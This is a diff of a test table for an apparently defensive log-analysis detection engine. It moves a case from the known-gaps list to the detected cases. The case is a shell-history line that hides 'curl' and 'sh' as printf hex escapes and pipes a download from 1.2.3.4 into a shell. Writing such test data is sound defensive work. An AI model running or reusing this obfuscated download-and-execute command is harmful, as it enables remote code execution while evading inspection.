@@ -84,11 +84,11 @@ CASES = [
     ('Regular check-ins to one address', 'conn.json', L('{"ts":%d,"id.orig_h":"10.0.0.8","id.resp_h":"203.0.113.9","id.resp_p":443,"pcap_event":"syn"}' % (1000000 + i * 60) for i in range(30)), {'regular_checkins'}),
     ('Normal: browsing one site', 'conn.json', L('{"ts":%d,"id.orig_h":"10.0.0.8","id.resp_h":"203.0.113.9","id.resp_p":443,"pcap_event":"syn"}' % (1000000 + i * i * 7 % 5000) for i in range(30)), set()),
     ('Normal: six people mistype once', 'auth.log', L(f'Dec 23 {i * 3:02d}:00:00 lab sshd[{i + 1}]: Failed password for user{i} from 192.168.1.{i + 1} port 4000 ssh2' for i in range(6)), set()),
+    ('Command hidden as hex codes', 'history.txt', "$(printf '\\x63\\x75\\x72\\x6c') http://1.2.3.4/x | $(printf '\\x73\\x68')", {'download_execute'}),
 ]
 # Attacks the engine is known not to catch yet. Reported, never hidden.
 GAPS = [
     ('Slow guessing, a new user name each time', 'auth.log', L(f'Dec 23 {i * 3:02d}:00:00 lab sshd[{i + 1}]: Failed password for user{i} from 198.51.100.{i + 1} port 4000 ssh2' for i in range(6)), {'password_spray'}),
-    ('Command hidden as hex codes', 'history.txt', "$(printf '\\x63\\x75\\x72\\x6c') http://1.2.3.4/x | $(printf '\\x73\\x68')", {'download_execute'}),
 ]
 
 
